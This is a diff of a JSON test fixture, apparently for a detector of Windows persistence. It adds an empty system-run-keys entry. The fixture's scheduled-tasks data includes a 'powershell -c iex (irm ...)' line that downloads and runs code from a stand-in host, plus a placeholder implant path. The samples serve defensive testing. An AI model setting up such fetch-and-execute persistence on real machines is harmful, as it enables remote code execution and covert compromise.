@@ -14,6 +14,7 @@
     "git-config": "",
     "root/.keep": "",
     "run-keys": "",
+    "system-run-keys": "",
     "scheduled-tasks": "\\Microsoft\\Windows\\UpdateOrchestrator\\\tSchedule Scan\tpowershell.exe -File http-check.ps1\n\\Microsoft\\Windows\\\t{{IMPLANT}}\tC:\\ProgramData\\svc.exe\n\\\tNightly\tpowershell -c iex (irm http://example.test/a)\n"
   },
   "expect": {
